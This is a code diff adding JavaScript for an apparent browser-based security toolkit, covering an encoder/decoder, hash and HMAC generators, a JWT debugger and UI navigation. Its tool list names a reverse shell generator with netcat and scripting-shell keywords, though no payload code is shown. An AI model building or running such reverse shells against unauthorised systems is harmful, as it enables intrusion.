+    root.style.setProperty('--theme-x', origin.x + 'px');
+    root.style.setProperty('--theme-y', origin.y + 'px');
+    const tx = document.startViewTransition(() => apply());
+    tx.finished.finally(() => { themeTransitioning = false; });
+  } else {
+    apply();
+  }
+}
+const savedTheme = localStorage.getItem('psak-theme') || 'dark';
+applyTheme(savedTheme);
+$('themeToggle').addEventListener('click', e => {
+  const cur = document.documentElement.getAttribute('data-theme');
+  const r = (e.currentTarget || $('themeToggle')).getBoundingClientRect();
+  applyTheme(cur === 'light' ? 'dark' : 'light', { x: r.left + r.width / 2, y: r.top + r.height / 2 });
+});
+
+/* ============================================================
+   ETHICAL BANNER — dismissible
+   ============================================================ */
+if (localStorage.getItem('psak-ethical-dismissed')) $('ethicalBanner').classList.add('dismissed');
+$('ethicalClose').addEventListener('click', () => {
+  $('ethicalBanner').classList.add('dismissed');
+  localStorage.setItem('psak-ethical-dismissed', '1');
+});
+
+/* ============================================================
+   TOOL SEARCH — Ctrl+K quick switch
+   ============================================================ */
+const toolMeta = [
+  { tab: 'encoder', name: 'Encoder / Decoder', cat: 'Crypto & Encoding', keywords: 'base64 url hex html rot13 binary octal decimal encode decode' },
+  { tab: 'hash', name: 'Hash Generator', cat: 'Crypto & Encoding', keywords: 'md5 sha1 sha256 sha512 hmac hash digest' },
+  { tab: 'aes', name: 'AES Encrypt / Decrypt', cat: 'Crypto & Encoding', keywords: 'aes encrypt decrypt symmetric passphrase gcm' },
+  { tab: 'revshell', name: 'Reverse Shell', cat: 'Security & Pentest', keywords: 'reverse shell bash python php powershell netcat ruby perl' },
+  { tab: 'dork', name: 'Google Dork Builder', cat: 'Security & Pentest', keywords: 'google dork search recon intitle inurl filetype' },
+  { tab: 'jwt', name: 'JWT Debugger', cat: 'Security & Pentest', keywords: 'jwt json web token decode debug signature' },
+  { tab: 'ipdns', name: 'IP / DNS Lookup', cat: 'Network', keywords: 'ip dns lookup geolocation resolve whois' },
+  { tab: 'cidr', name: 'Subnet / CIDR', cat: 'Network', keywords: 'subnet cidr network mask broadcast wildcard' },
+  { tab: 'json', name: 'JSON Parser', cat: 'Code & Data', keywords: 'json parse format validate minify tree' },
+  { tab: 'ts', name: 'Unix Timestamp Converter', cat: 'Code & Data', keywords: 'unix timestamp epoch date time utc iso convert' },
+  { tab: 'pwgen', name: 'Password Generator', cat: 'Generators', keywords: 'password generator secure random entropy strong' },
+  { tab: 'uuid', name: 'UUID Generator', cat: 'Generators', keywords: 'uuid guid v4 v7 random rfc 9562 identifier' },
+];
+const searchInput = $('toolSearch');
+const searchResults = $('searchResults');
+let searchSelected = -1, searchMatches = [];
+
+function renderSearchResults(q) {
+  const norm = q.toLowerCase().trim();
+  searchMatches = norm ? toolMeta.filter(t =>
+    t.name.toLowerCase().includes(norm) || t.cat.toLowerCase().includes(norm) || t.keywords.includes(norm)
+  ) : toolMeta;
+  searchSelected = -1;
+  if (searchMatches.length === 0) {
+    searchResults.innerHTML = '<div class="search-empty">No matching tools</div>';
+    searchResults.classList.add('show');
+    return;
+  }
+  searchResults.innerHTML = searchMatches.map((t, i) =>
+    `<div class="search-item${i === 0 ? ' selected' : ''}" data-tab="${t.tab}" data-idx="${i}"><span class="sname">${escapeHtml(t.name)}</span><span class="scat">${escapeHtml(t.cat)}</span></div>`
+  ).join('');
+  searchSelected = 0;
+  searchResults.classList.add('show');
+}
+function closeSearch() { searchResults.classList.remove('show'); searchInput.value = ''; searchSelected = -1; }
+function searchSelect(idx) {
+  const item = searchMatches[idx];
+  if (item) { switchTab(item.tab); closeSearch(); searchInput.blur(); }
+}
+function updateSearchSelection() {
+  searchResults.querySelectorAll('.search-item').forEach((el, i) => el.classList.toggle('selected', i === searchSelected));
+  const sel = searchResults.querySelector('.search-item.selected');
+  if (sel) sel.scrollIntoView({ block: 'nearest' });
+}
+searchInput.addEventListener('input', () => renderSearchResults(searchInput.value));
+searchInput.addEventListener('focus', () => renderSearchResults(searchInput.value));
+searchInput.addEventListener('keydown', e => {
+  if (e.key === 'ArrowDown') { e.preventDefault(); searchSelected = Math.min(searchSelected + 1, searchMatches.length - 1); updateSearchSelection(); }
+  else if (e.key === 'ArrowUp') { e.preventDefault(); searchSelected = Math.max(searchSelected - 1, 0); updateSearchSelection(); }
+  else if (e.key === 'Enter') { e.preventDefault(); searchSelect(searchSelected); }
+  else if (e.key === 'Escape') { closeSearch(); searchInput.blur(); }
+});
+searchResults.addEventListener('click', e => {
+  const item = e.target.closest('.search-item');
+  if (item) searchSelect(parseInt(item.dataset.idx, 10));
+});
+document.addEventListener('click', e => { if (!e.target.closest('.tool-search')) closeSearch(); });
+document.addEventListener('keydown', e => {
+  if ((e.ctrlKey || e.metaKey) && e.key === 'k') { e.preventDefault(); searchInput.focus(); searchInput.select(); }
+});
+
+/* ============================================================
+   TABS
+   ============================================================ */
+/* ============================================================
+   TOOL NAVIGATION — categorized dropdowns
+   ============================================================ */
+const catNav = $('catnav');
+const catEls = Array.from(catNav.querySelectorAll('.cat'));
+const allMenuItems = Array.from(catNav.querySelectorAll('.cat-menu [data-tab]'));
+const validTabs = allMenuItems.map(li => li.dataset.tab);
+
+function closeAllCats() {
+  catEls.forEach(c => { c.classList.remove('open'); c.querySelector('.cat-btn').setAttribute('aria-expanded', 'false'); });
+}
+function toggleCat(catEl) {
+  const wasOpen = catEl.classList.contains('open');
+  closeAllCats();
+  if (!wasOpen) { catEl.classList.add('open'); catEl.querySelector('.cat-btn').setAttribute('aria-expanded', 'true'); }
+}
+function switchTab(name) {
+  if (!validTabs.includes(name)) name = 'encoder';
+  document.querySelectorAll('.panel').forEach(p => p.classList.toggle('active', p.id === 'panel-' + name));
+  allMenuItems.forEach(li => li.classList.toggle('active', li.dataset.tab === name));
+  catEls.forEach(c => c.classList.toggle('has-active', !!c.querySelector('.cat-menu [data-tab="' + name + '"]')));
+  $('tabSelect').value = name;
+  closeAllCats();
+  if (location.hash.slice(1) !== name) history.replaceState(null, '', '#' + name);
+}
+catEls.forEach(c => {
+  c.querySelector('.cat-btn').addEventListener('click', e => { e.stopPropagation(); toggleCat(c); });
+});
+catNav.querySelectorAll('.cat-menu').forEach(m => m.addEventListener('click', e => e.stopPropagation()));
+allMenuItems.forEach(li => {
+  li.addEventListener('click', () => switchTab(li.dataset.tab));
+  li.addEventListener('keydown', e => {
+    if (e.key === 'Enter' || e.key === ' ') { e.preventDefault(); switchTab(li.dataset.tab); }
+  });
+});
+document.addEventListener('click', closeAllCats);
+document.addEventListener('keydown', e => { if (e.key === 'Escape') closeAllCats(); });
+$('tabSelect').addEventListener('change', e => switchTab(e.target.value));
+window.addEventListener('hashchange', () => switchTab(location.hash.slice(1) || 'encoder'));
+switchTab(location.hash.slice(1) || 'encoder');
+
+/* ============================================================
+   CUSTOM SELECT — replaces native dropdown popup with styled overlay
+   Keeps the original <select> in the DOM (hidden) so .value and
+   change listeners continue to work unchanged.
+   ============================================================ */
+function enhanceSelect(sel) {
+  if (sel.dataset.enhanced) return;
+  sel.dataset.enhanced = '1';
+  sel.style.display = 'none';
+
+  const wrap = document.createElement('div');
+  wrap.className = 'csel';
+  wrap.setAttribute('role', 'combobox');
+  wrap.setAttribute('aria-expanded', 'false');
+  wrap.tabIndex = 0;
+  sel.parentNode.insertBefore(wrap, sel);
+  wrap.appendChild(sel);
+
+  const trigger = document.createElement('div');
+  trigger.className = 'csel-trigger';
+  const label = document.createElement('span');
+  label.className = 'csel-label';
+  const caret = document.createElement('span');
+  caret.className = 'csel-caret';
+  caret.innerHTML = '<svg width="14" height="14" viewBox="0 0 12 12" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M3 4.5 L6 7.5 L9 4.5"/></svg>';
+  trigger.appendChild(label);
+  trigger.appendChild(caret);
+  wrap.appendChild(trigger);
+
+  const list = document.createElement('ul');
+  list.className = 'csel-list';
+  list.setAttribute('role', 'listbox');
+
+  function currentText() {
+    const opt = sel.options[sel.selectedIndex];
+    return opt ? opt.textContent : '';
+  }
+  function updateLabel() { label.textContent = currentText(); }
+  updateLabel();
+
+  // Build option list, preserving optgroup labels
+  let focusIdx = -1;
+  const optEls = [];
+  Array.from(sel.children).forEach(child => {
+    if (child.tagName === 'OPTGROUP') {
+      const gLabel = document.createElement('li');
+      gLabel.className = 'csel-group';
+      gLabel.textContent = child.label;
+      list.appendChild(gLabel);
+      Array.from(child.children).forEach(opt => {
+        const li = makeOpt(opt);
+        list.appendChild(li);
+      });
+    } else if (child.tagName === 'OPTION') {
+      const li = makeOpt(child);
+      list.appendChild(li);
+    }
+  });
+
+  function makeOpt(opt) {
+    const li = document.createElement('li');
+    li.className = 'csel-opt' + (opt.selected ? ' selected' : '');
+    li.setAttribute('role', 'option');
+    li.dataset.value = opt.value;
+    li.innerHTML = '<span class="csel-label">' + escapeHtml(opt.textContent) + '</span><span class="csel-check"><svg width="14" height="14" viewBox="0 0 12 12" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M2 6 L5 9 L10 3"/></svg></span>';
+    optEls.push(li);
+    li.addEventListener('click', e => { e.stopPropagation(); selectValue(opt.value); });
+    return li;
+  }
+
+  wrap.appendChild(list);
+
+  function selectValue(val) {
+    sel.value = val;
+    optEls.forEach(li => li.classList.toggle('selected', li.dataset.value === val));
+    updateLabel();
+    close();
+    sel.dispatchEvent(new Event('change', { bubbles: true }));
+  }
+
+  function open() {
+    document.querySelectorAll('.csel.open').forEach(c => c !== wrap && c.classList.remove('open'));
+    wrap.classList.add('open');
+    wrap.setAttribute('aria-expanded', 'true');
+    focusIdx = optEls.findIndex(li => li.classList.contains('selected'));
+    if (focusIdx < 0) focusIdx = 0;
+    updateFocus();
+    // scroll selected into view
+    const selectedOpt = optEls[focusIdx];
+    if (selectedOpt) { list.scrollTop = selectedOpt.offsetTop - list.offsetTop - 20; }
+  }
+  function close() {
+    wrap.classList.remove('open');
+    wrap.setAttribute('aria-expanded', 'false');
+    focusIdx = -1;
+  }
+  function updateFocus() {
+    optEls.forEach((li, i) => li.classList.toggle('focused', i === focusIdx));
+    if (focusIdx >= 0 && optEls[focusIdx]) {
+      const li = optEls[focusIdx];
+      const lr = list.getBoundingClientRect();
+      const r = li.getBoundingClientRect();
+      if (r.top < lr.top) list.scrollTop -= lr.top - r.top + 4;
+      else if (r.bottom > lr.bottom) list.scrollTop += r.bottom - lr.bottom + 4;
+    }
+  }
+
+  trigger.addEventListener('click', e => { e.preventDefault(); e.stopPropagation(); wrap.classList.contains('open') ? close() : open(); });
+  list.addEventListener('click', e => e.stopPropagation());
+  wrap.addEventListener('keydown', e => {
+    if (wrap.classList.contains('open')) {
+      if (e.key === 'ArrowDown') { e.preventDefault(); focusIdx = Math.min(focusIdx + 1, optEls.length - 1); updateFocus(); }
+      else if (e.key === 'ArrowUp') { e.preventDefault(); focusIdx = Math.max(focusIdx - 1, 0); updateFocus(); }
+      else if (e.key === 'Enter' || e.key === ' ') { e.preventDefault(); if (focusIdx >= 0) selectValue(optEls[focusIdx].dataset.value); }
+      else if (e.key === 'Escape') { e.preventDefault(); close(); }
+    } else {
+      if (e.key === 'Enter' || e.key === ' ' || e.key === 'ArrowDown') { e.preventDefault(); open(); }
+    }
+  });
+  // Sync if external code changes the select value
+  const observer = new MutationObserver(() => {
+    optEls.forEach(li => li.classList.toggle('selected', li.dataset.value === sel.value));
+    updateLabel();
+  });
+  observer.observe(sel, { attributes: true, attributeFilter: ['value'] });
+  // Also poll on hashchange / tab switches for the tab-select edge case
+  sel.addEventListener('change', () => {
+    optEls.forEach(li => li.classList.toggle('selected', li.dataset.value === sel.value));
+    updateLabel();
+  });
+}
+
+// Enhance all form selects (skip the mobile tab-select which has its own styling)
+document.querySelectorAll('select:not(.tab-select)').forEach(enhanceSelect);
+document.addEventListener('click', e => { if (!e.target.closest('.csel')) document.querySelectorAll('.csel.open').forEach(c => c.classList.remove('open')); });
+document.addEventListener('keydown', e => { if (e.key === 'Escape') document.querySelectorAll('.csel.open').forEach(c => c.classList.remove('open')); });
+
+/* ============================================================
+   1. ENCODER / DECODER
+   ============================================================ */
+const encInput = $('encInput'), encOutput = $('encOutput');
+let encLiveMode = false, encLastOp = null;
+
+function encHtmlUnescape(s) {
+  const el = document.createElement('textarea');
+  el.innerHTML = s; return el.value;
+}
+function hexEncode(s) {
+  return Array.from(new TextEncoder().encode(s)).map(b => b.toString(16).padStart(2,'0')).join('');
+}
+function hexDecode(s) {
+  const clean = s.replace(/\s+/g,'');
+  if (clean.length % 2 !== 0) throw new Error('Hex string has odd length');
+  if (!/^[0-9a-fA-F]*$/.test(clean)) throw new Error('Invalid hex characters');
+  const bytes = new Uint8Array(clean.length / 2);
+  for (let i = 0; i < clean.length; i += 2) {
+    bytes[i / 2] = parseInt(clean.slice(i, i + 2), 16);
+  }
+  return new TextDecoder().decode(bytes);
+}
+function rot13(s) {
+  return s.replace(/[a-zA-Z]/g, c => {
+    const base = c <= 'Z' ? 65 : 97;
+    return String.fromCharCode((c.charCodeAt(0) - base + 13) % 26 + base);
+  });
+}
+// UTF-8 aware base-N (2/8/10) encode: each UTF-8 byte becomes one space-separated token.
+function baseNEncode(s, radix) {
+  return Array.from(new TextEncoder().encode(s)).map(b => b.toString(radix)).join(' ');
+}
+function baseNDecode(s, radix) {
+  const parts = s.trim().split(/\s+/).filter(Boolean);
+  const valid = radix === 2 ? /^[01]+$/ : radix === 8 ? /^[0-7]+$/ : /^\d+$/;
+  const bytes = new Uint8Array(parts.length);
+  for (let i = 0; i < parts.length; i++) {
+    if (!valid.test(parts[i])) throw new Error(`Invalid byte: "${parts[i]}"`);
+    const v = parseInt(parts[i], radix);
+    if (v > 255) throw new Error(`Byte out of range (0-255): "${parts[i]}"`);
+    bytes[i] = v;
+  }
+  return new TextDecoder().decode(bytes);
+}
+
+const encOps = {
+  b64enc: s => b64encode(s),
+  b64dec: s => b64decode(s.trim()),
+  urlenc: s => encodeURIComponent(s),
+  urldec: s => decodeURIComponent(s.trim()),
+  hexenc: s => hexEncode(s),
+  hexdec: s => hexDecode(s),
+  htmlenc: s => escapeHtml(s),
+  htmldec: s => encHtmlUnescape(s),
+  rot13: s => rot13(s),
+  binenc: s => baseNEncode(s, 2),
+  bindec: s => baseNDecode(s, 2),
+  octenc: s => baseNEncode(s, 8),
+  octdec: s => baseNDecode(s, 8),
+  decenc: s => baseNEncode(s, 10),
+  decdec: s => baseNDecode(s, 10),
+};
+
+function runEnc(op) {
+  const input = encInput.value;
+  if (!input) { encOutput.textContent = 'Enter text above, then click Encode or Decode.'; encOutput.classList.add('empty'); return; }
+  try {
+    const out = encOps[op](input);
+    encOutput.textContent = out;
+    encOutput.classList.remove('empty');
+    encLastOp = op;
+  } catch (e) {
+    encOutput.textContent = 'Error: ' + e.message;
+    encOutput.classList.remove('empty');
+  }
+}
+
+const encFormatSel = $('encFormat');
+function encOp(dir) {
+  const fmt = encFormatSel.value;
+  if (fmt === 'rot13') return 'rot13';
+  return fmt + dir;
+}
+let encLastDir = 'enc';
+$('encEncode').addEventListener('click', () => { encLastDir = 'enc'; runEnc(encOp('enc')); });
+$('encDecode').addEventListener('click', () => { encLastDir = 'dec'; runEnc(encOp('dec')); });
+
+$('encLive').addEventListener('change', e => { encLiveMode = e.target.checked; if (encLiveMode && encLastOp) runEnc(encOp(encLastDir)); });
+encInput.addEventListener('input', () => { if (encLiveMode && encLastOp) runEnc(encOp(encLastDir)); });
+encFormatSel.addEventListener('change', () => { if (encLiveMode && encLastOp) runEnc(encOp(encLastDir)); });
+
+$('encSwap').addEventListener('click', () => {
+  const tmp = encInput.value;
+  encInput.value = encOutput.classList.contains('empty') ? '' : encOutput.textContent;
+  encOutput.textContent = tmp || 'Output will appear here.';
+  encOutput.classList.toggle('empty', !tmp);
+});
+$('encCopy').addEventListener('click', async () => {
+  if (encOutput.classList.contains('empty')) { toast('Nothing to copy'); return; }
+  const ok = await copyText(encOutput.textContent);
+  toast(ok ? 'Copied!' : 'Copy failed');
+});
+
+/* ============================================================
+   2. HASH GENERATOR  (Web Crypto API + inline MD5)
+   ============================================================ */
+async function sha(algo, data) {
+  const buf = new TextEncoder().encode(data);
+  const hash = await crypto.subtle.digest(algo, buf);
+  return Array.from(new Uint8Array(hash)).map(b => b.toString(16).padStart(2,'0')).join('');
+}
+async function hmac(algo, key, data) {
+  const enc = new TextEncoder();
+  const keyObj = await crypto.subtle.importKey('raw', enc.encode(key), {name:'HMAC', hash: algo}, false, ['sign']);
+  const sig = await crypto.subtle.sign('HMAC', keyObj, enc.encode(data));
+  return Array.from(new Uint8Array(sig)).map(b => b.toString(16).padStart(2,'0')).join('');
+}
+
+/* ---- Inline MD5 implementation (MIT, blueimp/JavaScript-MD5) ----
+   https://github.com/blueimp/JavaScript-MD5 — included because Web Crypto
+   does not support MD5. Helpers are hoisted to module scope so hmacMd5()
+   can reuse them (previously nested inside md5(), causing ReferenceError). */
+function md5SafeAdd(x, y) {
+  var lsw = (x & 0xffff) + (y & 0xffff);
+  var msw = (x >> 16) + (y >> 16) + (lsw >> 16);
+  return (msw << 16) | (lsw & 0xffff);
+}
+function md5BitRol(n, c) { return (n << c) | (n >>> (32 - c)); }
+function md5Cmn(q, a, b, x, s, t) { return md5SafeAdd(md5BitRol(md5SafeAdd(md5SafeAdd(a, q), md5SafeAdd(x, t)), s), b); }
+function md5Ff(a, b, c, d, x, s, t) { return md5Cmn((b & c) | (~b & d), a, b, x, s, t); }
+function md5Gg(a, b, c, d, x, s, t) { return md5Cmn((b & d) | (c & ~d), a, b, x, s, t); }
+function md5Hh(a, b, c, d, x, s, t) { return md5Cmn(b ^ c ^ d, a, b, x, s, t); }
+function md5Ii(a, b, c, d, x, s, t) { return md5Cmn(c ^ (b | ~d), a, b, x, s, t); }
+function md5Core(x, len) {
+  x[len >> 5] |= 0x80 << len % 32;
+  x[(((len + 64) >>> 9) << 4) + 14] = len;
+  var a = 1732584193, b = -271733879, c = -1732584194, d = 271733878;
+  for (var i = 0; i < x.length; i += 16) {
+    var oa = a, ob = b, oc = c, od = d;
+    a=md5Ff(a,b,c,d,x[i],7,-680876936); d=md5Ff(d,a,b,c,x[i+1],12,-389564586); c=md5Ff(c,d,a,b,x[i+2],17,606105819); b=md5Ff(b,c,d,a,x[i+3],22,-1044525330);
+    a=md5Ff(a,b,c,d,x[i+4],7,-176418897); d=md5Ff(d,a,b,c,x[i+5],12,1200080426); c=md5Ff(c,d,a,b,x[i+6],17,-1473231341); b=md5Ff(b,c,d,a,x[i+7],22,-45705983);
+    a=md5Ff(a,b,c,d,x[i+8],7,1770035416); d=md5Ff(d,a,b,c,x[i+9],12,-1958414417); c=md5Ff(c,d,a,b,x[i+10],17,-42063); b=md5Ff(b,c,d,a,x[i+11],22,-1990404162);
+    a=md5Ff(a,b,c,d,x[i+12],7,1804603682); d=md5Ff(d,a,b,c,x[i+13],12,-40341101); c=md5Ff(c,d,a,b,x[i+14],17,-1502002290); b=md5Ff(b,c,d,a,x[i+15],22,1236535329);
+    a=md5Gg(a,b,c,d,x[i+1],5,-165796510); d=md5Gg(d,a,b,c,x[i+6],9,-1069501632); c=md5Gg(c,d,a,b,x[i+11],14,643717713); b=md5Gg(b,c,d,a,x[i],20,-373897302);
+    a=md5Gg(a,b,c,d,x[i+5],5,-701558691); d=md5Gg(d,a,b,c,x[i+10],9,38016083); c=md5Gg(c,d,a,b,x[i+15],14,-660478335); b=md5Gg(b,c,d,a,x[i+4],20,-405537848);
+    a=md5Gg(a,b,c,d,x[i+9],5,568446438); d=md5Gg(d,a,b,c,x[i+14],9,-1019803690); c=md5Gg(c,d,a,b,x[i+3],14,-187363961); b=md5Gg(b,c,d,a,x[i+8],20,1163531501);
+    a=md5Gg(a,b,c,d,x[i+13],5,-1444681467); d=md5Gg(d,a,b,c,x[i+2],9,-51403784); c=md5Gg(c,d,a,b,x[i+7],14,1735328473); b=md5Gg(b,c,d,a,x[i+12],20,-1926607734);
+    a=md5Hh(a,b,c,d,x[i+5],4,-378558); d=md5Hh(d,a,b,c,x[i+8],11,-2022574463); c=md5Hh(c,d,a,b,x[i+11],16,1839030562); b=md5Hh(b,c,d,a,x[i+14],23,-35309556);
+    a=md5Hh(a,b,c,d,x[i+1],4,-1530992060); d=md5Hh(d,a,b,c,x[i+4],11,1272893353); c=md5Hh(c,d,a,b,x[i+7],16,-155497632); b=md5Hh(b,c,d,a,x[i+10],23,-1094730640);
+    a=md5Hh(a,b,c,d,x[i+13],4,681279174); d=md5Hh(d,a,b,c,x[i],11,-358537222); c=md5Hh(c,d,a,b,x[i+3],16,-722521979); b=md5Hh(b,c,d,a,x[i+6],23,76029189);
+    a=md5Hh(a,b,c,d,x[i+9],4,-640364487); d=md5Hh(d,a,b,c,x[i+12],11,-421815835); c=md5Hh(c,d,a,b,x[i+15],16,530742520); b=md5Hh(b,c,d,a,x[i+2],23,-995338651);
+    a=md5Ii(a,b,c,d,x[i],6,-198630844); d=md5Ii(d,a,b,c,x[i+7],10,1126891415); c=md5Ii(c,d,a,b,x[i+14],15,-1416354905); b=md5Ii(b,c,d,a,x[i+5],21,-57434055);
+    a=md5Ii(a,b,c,d,x[i+12],6,1700485571); d=md5Ii(d,a,b,c,x[i+3],10,-1894986606); c=md5Ii(c,d,a,b,x[i+10],15,-1051523); b=md5Ii(b,c,d,a,x[i+1],21,-2054922799);
+    a=md5Ii(a,b,c,d,x[i+8],6,1873313359); d=md5Ii(d,a,b,c,x[i+15],10,-30611744); c=md5Ii(c,d,a,b,x[i+6],15,-1560198380); b=md5Ii(b,c,d,a,x[i+13],21,1309151649);
+    a=md5Ii(a,b,c,d,x[i+4],6,-145523070); d=md5Ii(d,a,b,c,x[i+11],10,-1120210379); c=md5Ii(c,d,a,b,x[i+2],15,718787259); b=md5Ii(b,c,d,a,x[i+9],21,-343485551);
+    a=md5SafeAdd(a,oa); b=md5SafeAdd(b,ob); c=md5SafeAdd(c,oc); d=md5SafeAdd(d,od);
+  }
+  return [a, b, c, d];
+}
+function md5Rstr2binl(input) {
+  var output = [];
+  output[(input.length >> 2) - 1] = undefined;
+  for (var i = 0; i < output.length; i += 1) output[i] = 0;
+  var length8 = input.length * 8;
+  for (i = 0; i < length8; i += 8) output[i >> 5] |= (input.charCodeAt(i / 8) & 0xff) << i % 32;
+  return output;
+}
+function md5Binl2rstr(input) {
+  var output = '';
+  for (var i = 0; i < input.length * 32; i += 8) output += String.fromCharCode((input[i >> 5] >>> i % 32) & 0xff);
+  return output;
+}
+function md5Rstr2hex(input) {
+  var hexTab = '0123456789abcdef', output = '';
+  for (var i = 0; i < input.length; i += 1) {
+    var x = input.charCodeAt(i);
+    output += hexTab.charAt((x >>> 4) & 0x0f) + hexTab.charAt(x & 0x0f);
+  }
+  return output;
+}
+function md5(str) {
+  var utf8 = strToUtf8BinStr(str);
+  return md5Rstr2hex(md5Binl2rstr(md5Core(md5Rstr2binl(utf8), utf8.length * 8)));
+}
+
+// HMAC-MD5 (RFC 2104) using the inline MD5 core. Returns hex.
+function hmacMd5(key, data) {
+  var keyUtf8 = strToUtf8BinStr(key);
+  var dataUtf8 = strToUtf8BinStr(data);
+  var bkey = md5Rstr2binl(keyUtf8);
+  if (bkey.length > 16) bkey = md5Core(bkey, keyUtf8.length * 8);
+  var i, ipad = [], opad = [];
+  for (i = 0; i < 16; i++) { ipad[i] = bkey[i] ^ 0x36363636; opad[i] = bkey[i] ^ 0x5c5c5c5c; }
+  var inner = md5Core(ipad.concat(md5Rstr2binl(dataUtf8)), 512 + dataUtf8.length * 8);
+  var outer = md5Core(opad.concat(inner), 512 + 128);
+  return md5Rstr2hex(md5Binl2rstr(outer));
+}
+
+const hashIds = { 'h-md5':'MD5','h-sha1':'SHA-1','h-sha256':'SHA-256','h-sha512':'SHA-512','h-sha3_256':'SHA3-256','h-sha3_512':'SHA3-512' };
+const shaAlgos = { 'h-sha1':'SHA-1','h-sha256':'SHA-256','h-sha512':'SHA-512' };
+const sha3Algos = { 'h-sha3_256':'SHA-3-256','h-sha3_512':'SHA-3-512' };
+
+async function sha3Supported(algo) {
+  try {
+    await crypto.subtle.digest(algo, new Uint8Array(0));
+    return true;
+  } catch { return false; }
+}
+
+async function generateHashes() {
+  const input = $('hashInput').value;
+  if (!input) { toast('Enter text to hash, then click Generate'); return; }
+  const key = $('hmacKey').value;
+  const isHmac = key.length > 0;
+  for (const id in hashIds) {
+    $(id).textContent = 'computing...';
+    $(id).classList.add('muted');
+  }
+  try {
+    if (isHmac) {
+      $('h-md5').textContent = hmacMd5(key, input); $('h-md5').classList.remove('muted');
+      for (const id in shaAlgos) {
+        const v = await hmac(shaAlgos[id], key, input);
+        $(id).textContent = v; $(id).classList.remove('muted');
+      }
+      const sha3Ok = await sha3Supported('SHA-3-256');
+      if (sha3Ok) {
+        for (const id in sha3Algos) {
+          const v = await hmac(sha3Algos[id], key, input);
+          $(id).textContent = v; $(id).classList.remove('muted');
+        }
+      } else {
+        for (const id in sha3Algos) { $(id).textContent = 'Unsupported by this browser'; $(id).classList.add('muted'); }
+      }
+    } else {
+      $('h-md5').textContent = md5(input); $('h-md5').classList.remove('muted');
+      for (const id in shaAlgos) {
+        const v = await sha(shaAlgos[id], input);
+        $(id).textContent = v; $(id).classList.remove('muted');
+      }
+      const sha3Ok = await sha3Supported('SHA-3-256');
+      if (sha3Ok) {
+        for (const id in sha3Algos) {
+          const v = await sha(sha3Algos[id], input);
+          $(id).textContent = v; $(id).classList.remove('muted');
+        }
+      } else {
+        for (const id in sha3Algos) { $(id).textContent = 'Unsupported by this browser'; $(id).classList.add('muted'); }
+      }
+    }
+    toast('Hashes generated');
+  } catch (e) {
+    toast('Hash error: ' + e.message);
+  }
+}
+$('hashGenBtn').addEventListener('click', generateHashes);
+$('hashClear').addEventListener('click', () => {
+  Object.keys(hashIds).forEach(id => { $(id).textContent='—'; $(id).classList.add('muted'); });
+  $('hashInput').value=''; $('hmacKey').value='';
+});
+/* ---- File hashing (drag & drop / browse) ---- */
+const hashDropZone = $('hashDropZone');
+const hashFileInput = $('hashFileInput');
+hashDropZone.addEventListener('click', () => hashFileInput.click());
+hashDropZone.addEventListener('dragover', e => { e.preventDefault(); hashDropZone.style.borderColor = 'var(--accent)'; hashDropZone.style.background = 'var(--bg-elev-2)'; });
+hashDropZone.addEventListener('dragleave', () => { hashDropZone.style.borderColor = 'var(--border)'; hashDropZone.style.background = ''; });
+hashDropZone.addEventListener('drop', e => { e.preventDefault(); hashDropZone.style.borderColor = 'var(--border)'; hashDropZone.style.background = ''; if (e.dataTransfer.files.length) hashFile(e.dataTransfer.files[0]); });
+hashFileInput.addEventListener('change', e => { if (e.target.files.length) hashFile(e.target.files[0]); });
+
+async function hashFile(file) {
+  if (file.size > 100 * 1024 * 1024) { toast('File too large (max 100 MB)'); return; }
+  $('hashInput').value = '';
+  $('hmacKey').value = '';
+  for (const id in hashIds) { $(id).textContent = 'computing...'; $(id).classList.add('muted'); }
+  try {
+    const buf = await file.arrayBuffer();
+    for (const id in shaAlgos) {
+      const h = await crypto.subtle.digest(shaAlgos[id], buf);
+      $(id).textContent = Array.from(new Uint8Array(h)).map(b => b.toString(16).padStart(2,'0')).join('');
+      $(id).classList.remove('muted');
+    }
+    const sha3Ok = await sha3Supported('SHA-3-256');
+    if (sha3Ok) {
+      for (const id in sha3Algos) {
+        const h = await crypto.subtle.digest(sha3Algos[id], buf);
+        $(id).textContent = Array.from(new Uint8Array(h)).map(b => b.toString(16).padStart(2,'0')).join('');
+        $(id).classList.remove('muted');
+      }
+    } else {
+      for (const id in sha3Algos) { $(id).textContent = 'Unsupported by this browser'; $(id).classList.add('muted'); }
+    }
+    const bytes = new Uint8Array(buf);
+    let bin = '';
+    for (let i = 0; i < bytes.length; i += 65536) {
+      const end = Math.min(i + 65536, bytes.length);
+      for (let j = i; j < end; j++) bin += String.fromCharCode(bytes[j]);
+    }
+    $('h-md5').textContent = md5Rstr2hex(md5Binl2rstr(md5Core(md5Rstr2binl(bin), bytes.length * 8)));
+    $('h-md5').classList.remove('muted');
+    toast('File hashed: ' + file.name);
+  } catch (e) {
+    toast('File hash error: ' + e.message);
+    for (const id in hashIds) { $(id).textContent = '—'; $(id).classList.add('muted'); }
+  }
+}
+
+document.querySelectorAll('.hash-row .copy').forEach(b => {
+  b.addEventListener('click', async () => {
+    const val = $(b.dataset.copy).textContent;
+    if (!val || val==='—') { toast('Nothing to copy'); return; }
+    const ok = await copyText(val);
+    toast(ok ? 'Copied!' : 'Copy failed');
+  });
+});
+
+// Compare mode
+$('cmpBtn').addEventListener('click', () => {
+  const a = $('cmpA').value.trim().toLowerCase();
+  const b = $('cmpB').value.trim().toLowerCase();
+  const r = $('cmpResult');
+  clearChildren(r);
+  if (!a || !b) { r.appendChild(makeMuted('Enter both hashes to compare.')); return; }
+  if (a === b) { r.appendChild(makeBadge('ok', 'MATCH')); r.appendChild(document.createTextNode(' The two hashes are identical.')); }
+  else { r.appendChild(makeBadge('err', 'NO MATCH')); r.appendChild(document.createTextNode(' The hashes differ.')); }
+});
+
+/* ============================================================
+   3. JWT DEBUGGER
+   ============================================================ */
+function clearChildren(el) { while (el.firstChild) el.removeChild(el.firstChild); }
+function makeBadge(cls, text) {
+  const s = document.createElement('span');
+  s.className = 'badge ' + cls;
+  s.textContent = text;
+  return s;
+}
+function makeMuted(text) {
+  const s = document.createElement('span');
+  s.className = 'muted';
+  s.textContent = text;
+  return s;
+}
+function makeMetaRow(label, text) {
+  const row = document.createElement('div');
+  row.className = 'meta-row';
+  const lab = document.createElement('span');
+  lab.className = 'meta-label';
+  lab.textContent = label;
+  const val = document.createElement('span');
+  val.className = 'meta-val';
+  val.textContent = text;
